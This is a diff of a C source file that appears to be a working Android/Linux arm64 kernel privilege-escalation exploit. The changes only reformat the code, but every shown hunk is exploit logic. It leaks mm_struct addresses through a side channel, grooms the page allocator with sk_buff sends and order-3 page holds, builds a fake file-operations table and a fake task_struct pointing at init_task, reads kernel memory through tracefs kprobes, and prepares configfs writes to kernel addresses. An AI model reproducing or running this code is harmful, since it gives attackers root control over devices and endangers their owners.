@@ -152,8 +152,7 @@ char ashmem_path[256] = "/dev/ashmem";
 
 void setup_kernelsnitch(void) {
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
-  ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
+  ks = kernelsnitch_setup(MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
 }
 
 int kernelsnitch_collisions_ready(void) {
@@ -221,27 +220,26 @@ void log_startup_context(void) {
           values[i][len] = 0;
         }
       }
-      snprintf(limits, sizeof(limits), "NoNewPrivs=%s Seccomp=%s "
-               "Seccomp_filters=%s", values[0], values[1], values[2]);
+      snprintf(limits, sizeof(limits),
+               "NoNewPrivs=%s Seccomp=%s "
+               "Seccomp_filters=%s",
+               values[0], values[1], values[2]);
     }
   }
   pr_success("startup context pid=%d uid=%u euid=%u gid=%u egid=%u attr=%s enforce=%s\n",
-             getpid(), getuid(), geteuid(), getgid(), getegid(), attr,
-             enforce);
+             getpid(), getuid(), geteuid(), getgid(), getegid(), attr, enforce);
   pr_success("startup limits pid=%d %s\n", getpid(), limits);
-  pr_success("build config pid=%d label=%s slide=pselect main=exp64\n",
-             getpid(), BUILD_VARIANT_LABEL);
-  pr_success("p0 profile pid=%d phys_offset=%016llx kernel_phys_load=%016llx "
-             "delta=%016llx slide_logger=%016llx bootid_data=%016llx "
-             "init_task=%016llx root_tg=%016llx sysctl_bootid=%016llx\n",
-             getpid(), (unsigned long long)P0_PHYS_OFFSET,
-             (unsigned long long)P0_KERNEL_PHYS_LOAD,
-             (unsigned long long)P0_KERNEL_PHYS_DELTA,
-             (unsigned long long)SLIDE_NFULNL_LOGGER,
-             (unsigned long long)SLIDE_RANDOM_BOOT_ID_DATA,
-             (unsigned long long)SLIDE_INIT_TASK,
-             (unsigned long long)SLIDE_ROOT_TASK_GROUP,
-             (unsigned long long)SLIDE_SYSCTL_BOOTID);
+  pr_success("build config pid=%d label=%s slide=pselect main=exp64\n", getpid(),
+             BUILD_VARIANT_LABEL);
+  pr_success(
+      "p0 profile pid=%d phys_offset=%016llx kernel_phys_load=%016llx "
+      "delta=%016llx slide_logger=%016llx bootid_data=%016llx "
+      "init_task=%016llx root_tg=%016llx sysctl_bootid=%016llx\n",
+      getpid(), (unsigned long long)P0_PHYS_OFFSET,
+      (unsigned long long)P0_KERNEL_PHYS_LOAD, (unsigned long long)P0_KERNEL_PHYS_DELTA,
+      (unsigned long long)SLIDE_NFULNL_LOGGER,
+      (unsigned long long)SLIDE_RANDOM_BOOT_ID_DATA, (unsigned long long)SLIDE_INIT_TASK,
+      (unsigned long long)SLIDE_ROOT_TASK_GROUP, (unsigned long long)SLIDE_SYSCTL_BOOTID);
 }
 
 void disable_rseq_for_thread(void) {
@@ -292,15 +290,13 @@ void init_ashmem_path(void) {
   if (dir && have_base) {
     struct dirent *de;
     while ((de = readdir(dir)) != NULL) {
-      if (strncmp(de->d_name, "ashmem", 6) != 0 ||
-          strcmp(de->d_name, "ashmem") == 0) {
+      if (strncmp(de->d_name, "ashmem", 6) != 0 || strcmp(de->d_name, "ashmem") == 0) {
         continue;
       }
 
       char path[256];
       snprintf(path, sizeof(path), "/dev/%s", de->d_name);
-      if (same_rdev_path(path, base.st_rdev) &&
-          try_cache_ashmem_path(path)) {
+      if (same_rdev_path(path, base.st_rdev) && try_cache_ashmem_path(path)) {
         closedir(dir);
         return;
       }
@@ -418,8 +414,7 @@ int try_set_ashmem_name_blob(int fd, const unsigned char *blob, size_t len) {
   }
 
   for (size_t i = len; i > 0; i--) {
-    if (blob[i - 1] == 0 &&
-        try_put_blob_zero_at(fd, blob, i - 1) != 0) {
+    if (blob[i - 1] == 0 && try_put_blob_zero_at(fd, blob, i - 1) != 0) {
       return -1;
     }
   }
@@ -465,7 +460,7 @@ void kill_child(pid_t child) {
 }
 
 void close_reclaim_sockets(void) {
-  init_reclaim_sv();   /* zero-init guard: never close() fd 0 by accident */
+  init_reclaim_sv(); /* zero-init guard: never close() fd 0 by accident */
   for (int b = 0; b < SKB_RECLAIM_BATCHES; b++)
     reclaim_batch_close(b);
 }
@@ -536,7 +531,7 @@ int clone_memfd(void) {
  */
 
 #define VERIFY_TRACEFS_ROOT "/sys/kernel/tracing"
-#define VERIFY_KPROBE_NAME  "cvekv"
+#define VERIFY_KPROBE_NAME "cvekv"
 
 static int verify_tracefs_write(const char *path, const char *value) {
   int fd = open(path, O_WRONLY | O_CLOEXEC);
@@ -548,7 +543,7 @@ static int verify_tracefs_write(const char *path, const char *value) {
   return wrote == (ssize_t)len;
 }
 
-static int kprobe_verify_state = -1;   /* -1 untried, 0 unavailable, 1 ready */
+static int kprobe_verify_state = -1; /* -1 untried, 0 unavailable, 1 ready */
 static char kprobe_verify_func[64];
 
 static int kprobe_verify_init(void) {
@@ -556,31 +551,26 @@ static int kprobe_verify_init(void) {
     return kprobe_verify_state;
   kprobe_verify_state = 0;
   static const char *funcs[] = {
-    "__arm64_sys_getuid",
-    "__arm64_sys_getpid",
-    "__arm64_sys_gettid",
+      "__arm64_sys_getuid",
+      "__arm64_sys_getpid",
+      "__arm64_sys_gettid",
   };
   for (size_t i = 0; i < sizeof(funcs) / sizeof(funcs[0]); i++) {
     char cmd[256];
     char enpath[192];
     /* drop any stale event, then try a probe read of _text itself */
-    verify_tracefs_write(
-        VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
-    snprintf(cmd, sizeof(cmd),
-             "p:" VERIFY_KPROBE_NAME " %s @_text+0:x64", funcs[i]);
+    verify_tracefs_write(VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
+    snprintf(cmd, sizeof(cmd), "p:" VERIFY_KPROBE_NAME " %s @_text+0:x64", funcs[i]);
     if (!verify_tracefs_write(VERIFY_TRACEFS_ROOT "/kprobe_events", cmd))
       continue;
     snprintf(enpath, sizeof(enpath),
-             VERIFY_TRACEFS_ROOT "/events/kprobes/" VERIFY_KPROBE_NAME
-             "/enable");
+             VERIFY_TRACEFS_ROOT "/events/kprobes/" VERIFY_KPROBE_NAME "/enable");
     int ok = verify_tracefs_write(enpath, "1");
     if (ok)
       verify_tracefs_write(enpath, "0");
-    verify_tracefs_write(
-        VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
+    verify_tracefs_write(VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
     if (ok) {
-      snprintf(kprobe_verify_func, sizeof(kprobe_verify_func),
-               "%s", funcs[i]);
+      snprintf(kprobe_verify_func, sizeof(kprobe_verify_func), "%s", funcs[i]);
       kprobe_verify_state = 1;
       break;
     }
@@ -591,11 +581,9 @@ static int kprobe_verify_init(void) {
 static void kprobe_verify_delete(void) {
   char enpath[192];
   snprintf(enpath, sizeof(enpath),
-           VERIFY_TRACEFS_ROOT "/events/kprobes/" VERIFY_KPROBE_NAME
-           "/enable");
+           VERIFY_TRACEFS_ROOT "/events/kprobes/" VERIFY_KPROBE_NAME "/enable");
   verify_tracefs_write(enpath, "0");
-  verify_tracefs_write(
-      VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
+  verify_tracefs_write(VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
 }
 
 /* Read kv[0..3] (direct-map KVAs) via one kprobe event fired by getuid(). */
@@ -606,17 +594,13 @@ static int kprobe_read_quad(const uintptr_t kv[4], uint64_t out[4]) {
   char cmd[768];
   char enpath[192];
   snprintf(enpath, sizeof(enpath),
-           VERIFY_TRACEFS_ROOT "/events/kprobes/" VERIFY_KPROBE_NAME
-           "/enable");
-  verify_tracefs_write(
-      VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
+           VERIFY_TRACEFS_ROOT "/events/kprobes/" VERIFY_KPROBE_NAME "/enable");
+  verify_tracefs_write(VERIFY_TRACEFS_ROOT "/kprobe_events", "-:" VERIFY_KPROBE_NAME);
   snprintf(cmd, sizeof(cmd),
            "p:" VERIFY_KPROBE_NAME " %s "
            "@_text%+lld:x64 @_text%+lld:x64 @_text%+lld:x64 @_text%+lld:x64",
-           kprobe_verify_func,
-           (long long)((long)kv[0] - (long)text),
-           (long long)((long)kv[1] - (long)text),
-           (long long)((long)kv[2] - (long)text),
+           kprobe_verify_func, (long long)((long)kv[0] - (long)text),
+           (long long)((long)kv[1] - (long)text), (long long)((long)kv[2] - (long)text),
            (long long)((long)kv[3] - (long)text));
   if (!verify_tracefs_write(VERIFY_TRACEFS_ROOT "/kprobe_events", cmd))
     return 0;
@@ -641,15 +625,14 @@ static int kprobe_read_quad(const uintptr_t kv[4], uint64_t out[4]) {
   buf[n] = 0;
   /* take the last matching record (ours) */
   char *rec = NULL;
-  for (char *q = buf; (q = strstr(q, VERIFY_KPROBE_NAME ":")); )
+  for (char *q = buf; (q = strstr(q, VERIFY_KPROBE_NAME ":"));)
     rec = q++;
   if (!rec)
     return 0;
   char *args = strstr(rec, "arg1=");
   unsigned long long v[4];
-  if (!args ||
-      sscanf(args, "arg1=0x%llx arg2=0x%llx arg3=0x%llx arg4=0x%llx",
-             &v[0], &v[1], &v[2], &v[3]) != 4)
+  if (!args || sscanf(args, "arg1=0x%llx arg2=0x%llx arg3=0x%llx arg4=0x%llx", &v[0],
+                      &v[1], &v[2], &v[3]) != 4)
     return 0;
   for (int i = 0; i < 4; i++)
     out[i] = (uint64_t)v[i];
@@ -690,8 +673,8 @@ static void track_mm_page(uintptr_t base, const char *stage) {
   };
   uint64_t out[4] = {0, 0, 0, 0};
   if (!kprobe_read_quad(kv, out)) {
-    pr_info("mmtrack %s base=%016zx page=%016zx: kprobe read failed\n",
-            stage, base, page);
+    pr_info("mmtrack %s base=%016zx page=%016zx: kprobe read failed\n", stage, base,
+            page);
     return;
   }
   uint32_t counters = (uint32_t)out[1];
@@ -705,18 +688,17 @@ static void track_mm_page(uintptr_t base, const char *stage) {
   pr_info("mmtrack %s base=%016zx page=%016zx slab_cache=%016zx "
           "counters=%08x inuse=%u frozen=%u lru=%016zx node=%016zx "
           "nr_partial=%llu\n",
-          stage, base, page, (uintptr_t)out[0], counters,
-          counters & 0xffff, (counters >> 31) & 1, (uintptr_t)out[2],
-          (uintptr_t)out[3], nr_partial);
+          stage, base, page, (uintptr_t)out[0], counters, counters & 0xffff,
+          (counters >> 31) & 1, (uintptr_t)out[2], (uintptr_t)out[3], nr_partial);
 }
 
 static int verify_fops_on_page(uintptr_t base) {
   uintptr_t read_kva = base + SKB_DATA_DELTA + FOPS_TABLE_OFF + FOPS_READ_OFF;
   uintptr_t kv[4] = {
-    read_kva,
-    read_kva + (FOPS_WRITE_OFF - FOPS_READ_OFF),
-    read_kva + (FOPS_IOCTL_OFF - FOPS_READ_OFF),
-    base + SKB_DATA_DELTA + W0_OFF,
+      read_kva,
+      read_kva + (FOPS_WRITE_OFF - FOPS_READ_OFF),
+      read_kva + (FOPS_IOCTL_OFF - FOPS_READ_OFF),
+      base + SKB_DATA_DELTA + W0_OFF,
   };
   uint64_t out[4];
   if (!kprobe_read_quad(kv, out)) {
@@ -726,7 +708,7 @@ static int verify_fops_on_page(uintptr_t base) {
       pr_warning("page verify: tracefs kprobe unavailable; "
                  "proceeding unverified\n");
     }
-    return 1;   /* no backend: proceed unverified (device flow) */
+    return 1; /* no backend: proceed unverified (device flow) */
   }
   /* fops slots hold kCFI .cfi_jt canonical addresses (see put_fake_fops_table) */
   if (out[0] != text_addr(CONFIGFS_READ_FILE_JT))
@@ -749,8 +731,8 @@ static int verify_fops_on_page(uintptr_t base) {
  * allocation needs to split the leak page before the skb send grabs it. */
 static void prefill_order0_buddy(void) {
   size_t len = (size_t)env_int_range("RECLAIM_ORDER0_MB", 16, 1, 256) << 20;
-  unsigned char *p = mmap(NULL, len, PROT_READ | PROT_WRITE,
-                          MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+  unsigned char *p =
+      mmap(NULL, len, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
   if (p == MAP_FAILED)
     return;
   for (size_t off = 0; off < len; off += PAGE_SIZE)
@@ -839,7 +821,7 @@ static void order3_hold_begin(const struct msghdr *msg) {
       break;
     }
     skbs += sent;
-    pages += (long)sent * 2;   /* 64KB skb = 2 order-3 frag pages */
+    pages += (long)sent * 2; /* 64KB skb = 2 order-3 frag pages */
     free3 = buddyinfo_order3_free();
   }
   pr_info("mm order3 absorb: pairs=%d skbs=%d free3 %ld -> %ld (target=%ld)\n",
@@ -847,7 +829,7 @@ static void order3_hold_begin(const struct msghdr *msg) {
 }
 
 static void order3_hold_end(void) {
-  if (!order3_hold_inited)   /* zero-init guard: never close() fd 0 */
+  if (!order3_hold_inited) /* zero-init guard: never close() fd 0 */
     return;
   for (int p = 0; p < order3_hold_pairs; p++) {
     for (int i = 0; i < 2; i++) {
@@ -864,8 +846,7 @@ static void drain_reclaim_pair(int pair) {
   unsigned char junk[65536];
 
   for (;;) {
-    ssize_t got = recv(reclaim_sv[rb_cur][pair][1], junk, sizeof(junk),
-                       MSG_DONTWAIT);
+    ssize_t got = recv(reclaim_sv[rb_cur][pair][1], junk, sizeof(junk), MSG_DONTWAIT);
     if (got <= 0)
       break;
   }
@@ -942,18 +923,15 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
       put32(p, FAKE_TASK_OFF + FAKE_TASK_PI_LOCK_OFF, 0);
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0);
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_TASK_GROUP_OFF,
-            text_addr(ROOT_TASK_GROUP));
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_TOP_TASK_OFF,
-            text_addr(INIT_TASK));
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_TASK_GROUP_OFF, text_addr(ROOT_TASK_GROUP));
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_TOP_TASK_OFF, text_addr(INIT_TASK));
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_BLOCKED_ON_OFF, 0);
       /* try_to_wake_up hardening: state=0 makes it bail at the +0x18 gate;
        * on_rq=0 selects the cpus_ptr path; a real cpumask prevents the
        * NULL cpus_ptr deref at try_to_wake_up+0x740 (stamp panic). */
       put64(p, FAKE_TASK_OFF + FAKE_TASK_STATE_OFF, 0);
       put32(p, FAKE_TASK_OFF + FAKE_TASK_ON_RQ_OFF, 0);
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_CPUS_PTR_OFF,
-            text_addr(CPU_POSSIBLE_MASK));
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_CPUS_PTR_OFF, text_addr(CPU_POSSIBLE_MASK));
 
       /* fops table; .llseek MUST be 0 (sacrificed by the rb write). */
       put_fake_fops_table(p, FOPS_TABLE_OFF);
@@ -977,8 +955,8 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
     for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
       unsigned char *p = skb_buf + chunk;
-      for (size_t off = SLIDE_RECLAIM_SCAN_PHASE;
-           off + 0x20 <= ORDER3_SIZE; off += 0x20) {
+      for (size_t off = SLIDE_RECLAIM_SCAN_PHASE; off + 0x20 <= ORDER3_SIZE;
+           off += 0x20) {
         put64(p, off + 0x08, 0x4141000000000000ULL | off);
       }
     }
@@ -1099,7 +1077,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 }
 
 uintptr_t prepare_kernel_page(int payload_mode) {
-  reclaim_batch_next();   /* never close the previous batch: see reclaim_sv */
+  reclaim_batch_next(); /* never close the previous batch: see reclaim_sv */
   mm_objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
   prepare_ctxs();
 
@@ -1120,8 +1098,8 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
   int ks_verbose = env_int_range("KERNELSNITCH_VERBOSE", 0, 0, 1);
-  ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, ks_verbose, 0);
+  ks = kernelsnitch_setup(MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS,
+                          ks_verbose, 0);
 
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     pre_ctx.childs[i] = clone_child();
@@ -1184,8 +1162,8 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
   last_leaked_mm = leaked;
-  pr_info("mm leaked=%016zx base=%016zx object_index=%zu\n",
-          leaked, base, (leaked - base) / MM_STRUCT_SZ);
+  pr_info("mm leaked=%016zx base=%016zx object_index=%zu\n", leaked, base,
+          (leaked - base) / MM_STRUCT_SZ);
   if (!prepare_skb_payload(base, payload_mode)) {
     kernelsnitch_cleanup(ks);
     ks = NULL;
@@ -1204,8 +1182,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   if (oppo_teardown) {
     SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv[rb_cur][0]));
     int sndbuf = 1 << 20;
-    setsockopt(reclaim_sv[rb_cur][0][0], SOL_SOCKET, SO_SNDBUF, &sndbuf,
-               sizeof(sndbuf));
+    setsockopt(reclaim_sv[rb_cur][0][0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
     int reclaim_flags = fcntl(reclaim_sv[rb_cur][0][0], F_GETFL, 0);
     if (reclaim_flags >= 0) {
       fcntl(reclaim_sv[rb_cur][0][0], F_SETFL, reclaim_flags | O_NONBLOCK);
@@ -1311,11 +1288,13 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   if (oppo_teardown) {
     for (; wn < WARM_N; wn++) {
       warm_fds[wn] = clone_memfd();
-      if (warm_fds[wn] < 0) break;
+      if (warm_fds[wn] < 0)
+        break;
     }
     for (int i = 0; i < 200; i++) {
       int fd = clone_memfd();
-      if (fd < 0) break;
+      if (fd < 0)
+        break;
       SYSCHK(close(fd));
     }
   }
@@ -1384,8 +1363,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   int drain_sends = env_flag("SKB_DRAIN_SENDS", 0);
   int reclaim_want =
       env_int_range("PAGE_RECLAIM_SENDS",
-                    drain_sends ? SKB_RECLAIM_SENDS : SKB_RECLAIM_PAIRS * 3,
-                    1, 64);
+                    drain_sends ? SKB_RECLAIM_SENDS : SKB_RECLAIM_PAIRS * 3, 1, 64);
   last_skb_reclaim_want = reclaim_want;
   int skb_sent = 0;
   if (oppo_teardown) {
@@ -1393,8 +1371,8 @@ uintptr_t prepare_kernel_page(int payload_mode) {
       errno = 0;
       ssize_t sent = sendmsg(reclaim_sv[rb_cur][0][0], &msg, MSG_DONTWAIT);
       int saved_errno = errno;
-      pr_info("sk_buff reclaim send %d/%d ret=%zd errno=%d\n",
-              i + 1, reclaim_want, sent, saved_errno);
+      pr_info("sk_buff reclaim send %d/%d ret=%zd errno=%d\n", i + 1, reclaim_want, sent,
+              saved_errno);
       if (sent > 0) {
         skb_sent++;
       } else {
@@ -1458,16 +1436,14 @@ uintptr_t prepare_kernel_page(int payload_mode) {
    * at the next round's order3_hold_begin(). */
   if (!oppo_teardown)
     order3_hold_end();
-  track_mm_page(base, "drained");   /* post-capture: can only steal a */
-  track_mm_page(base, "sent");      /* harmless split-remainder page   */
+  track_mm_page(base, "drained"); /* post-capture: can only steal a */
+  track_mm_page(base, "sent");    /* harmless split-remainder page   */
 
-  pr_info("mm skb reclaim sends=%d/%d (pairs=%d%s)\n",
-          skb_sent, reclaim_want,
+  pr_info("mm skb reclaim sends=%d/%d (pairs=%d%s)\n", skb_sent, reclaim_want,
           oppo_teardown ? 1 : SKB_RECLAIM_PAIRS,
           oppo_teardown ? " oppo" : (drain_sends ? " drain" : " hold"));
 
-  if (!oppo_teardown && payload_mode == PAGE_PAYLOAD_FOPS &&
-      !verify_fops_on_page(base)) {
+  if (!oppo_teardown && payload_mode == PAGE_PAYLOAD_FOPS && !verify_fops_on_page(base)) {
     pr_warning("skb reclaim: fops signature missing at base %016zx\n", base);
     kernelsnitch_cleanup(ks);
     ks = NULL;
@@ -1496,8 +1472,7 @@ uintptr_t prepare_good_kernel_page(int payload_mode) {
   int max_attempts = KERNEL_PAGE_SETUP_ATTEMPTS;
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
     max_attempts = SLIDE_KERNEL_PAGE_SETUP_ATTEMPTS;
-  } else if (payload_mode == PAGE_PAYLOAD_FOPS ||
-             payload_mode == PAGE_PAYLOAD_exp64) {
+  } else if (payload_mode == PAGE_PAYLOAD_FOPS || payload_mode == PAGE_PAYLOAD_exp64) {
     max_attempts = FOPS_KERNEL_PAGE_SETUP_ATTEMPTS;
   }
   for (int attempt = 1; attempt <= max_attempts; attempt++) {
@@ -1505,8 +1480,7 @@ uintptr_t prepare_good_kernel_page(int payload_mode) {
     if (base) {
       return base;
     }
-    pr_warning("prepare_kernel_page retry %d/%d\n", attempt,
-               max_attempts);
+    pr_warning("prepare_kernel_page retry %d/%d\n", attempt, max_attempts);
   }
   pr_warning("prepare_kernel_page did not find usable nonzero source pointers\n");
   return 0;
@@ -1529,7 +1503,9 @@ void g_cfg_lock_enter(void) {
   pthread_once(&g_cfg_lock_once, g_cfg_lock_init);
   pthread_mutex_lock(&g_cfg_lock);
 }
-void g_cfg_lock_leave(void) { pthread_mutex_unlock(&g_cfg_lock); }
+void g_cfg_lock_leave(void) {
+  pthread_mutex_unlock(&g_cfg_lock);
+}
 
 ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len) {
   if (!is_kernel_ptr(target)) {
